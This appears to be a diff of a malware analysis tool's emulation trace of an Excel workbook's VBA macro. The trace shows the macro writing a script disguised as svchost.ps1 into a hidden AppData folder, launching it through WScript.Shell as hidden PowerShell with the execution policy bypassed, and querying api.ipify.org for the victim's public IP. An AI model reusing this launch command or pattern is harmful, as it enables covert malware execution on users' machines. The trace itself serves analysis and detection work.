@@ -1,5 +1,4 @@
 PCODE:project                                    , Decode          , project=1 source=b0b472740b65d95b58fb9f5d559e6e3db57f45a461abcea4595541d59274b5b7
-PCODE:ورقة1                                     , Decode          , compiled_size=1008, body_size=14, lines=1, instructions=1
 PCODE:ThisWorkbook                              , Decode          , compiled_size=94313, body_size=74246, lines=1318, instructions=7891
 PCODE:ThisWorkbook:1                            , Decompiled      , comment " ???????????????????????????????????????????????????????????????"
 PCODE:ThisWorkbook:2                            , Decompiled      , comment " \u{c7}\u{e1}\u{cc}\u{e3}\u{e5}\u{e6}\u{d1}\u{ed}\u{c9} \u{c7}\u{e1}\u{ed}\u{e3}\u{e4}\u{ed}\u{c9} - \u{e6}\u{d2}\u{c7}\u{d1}\u{c9} \u{c7}\u{e1}\u{cf}\u{dd}\u{c7}\u{da} - \u{cc}\u{e5}\u{c7}\u{d2} \u{c7}\u{e1}\u{c3}\u{e3}\u{e4} \u{c7}\u{e1}\u{de}\u{e6}\u{e3}\u{ed}"
@@ -1181,7 +1180,7 @@ PCODE:ThisWorkbook:190                           , HostAction        , objObj26[
 PCODE:ThisWorkbook:191                           , HostAction        , objObj26[Scripting.TextStream].Close
 PCODE:ThisWorkbook:197                           , FullEvaluation    , datMgr97 -> CreateObject("WScript.Shell")
 PCODE:ThisWorkbook:200                           , StringValue       , datObj87 -> "C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData\\svchost.ps1"
-PCODE:ThisWorkbook:200                           , HostAction        , datMgr97[WScript.Shell].Run("powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -NoProfile -NonInteractive -File \"\"C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData\\svchost.ps1\"\"", 0, 0)
+PCODE:ThisWorkbook:200                           , HostAction        , datMgr97[WScript.Shell].Run("powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -NoProfile -NonInteractive -File \"C:\\Users\\Public\\AppData\\Roaming\\Microsoft\\Windows\\SystemData\\svchost.ps1\"", 0, 0)
 PCODE:ThisWorkbook:1236                          , FullEvaluation    , docData61 -> CreateObject("MSXML2.ServerXMLHTTP.6.0")
 PCODE:ThisWorkbook:1238                          , PartialEvaluation , docData61[MSXML2.ServerXMLHTTP.6.0].setTimeouts(3000, 3000, 5000, 5000)
 PCODE:ThisWorkbook:1239                          , HostAction        , docData61[MSXML2.ServerXMLHTTP.6.0].Open("GET", "https://api.ipify.org", 0)
@@ -1200,3 +1199,4 @@ PCODE:ThisWorkbook:1305                          , PartialEvaluation , Hex(Asc(u
 PCODE:ThisWorkbook:1305                          , PartialEvaluation , Asc(usrSvc90)
 PCODE:ThisWorkbook:1308                          , PartialEvaluation , Hex(Asc(usrSvc90))
 PCODE:ThisWorkbook:1308                          , PartialEvaluation , Asc(usrSvc90)
+PCODE:ورقة1                                     , Decode          , compiled_size=1008, body_size=14, lines=1, instructions=1
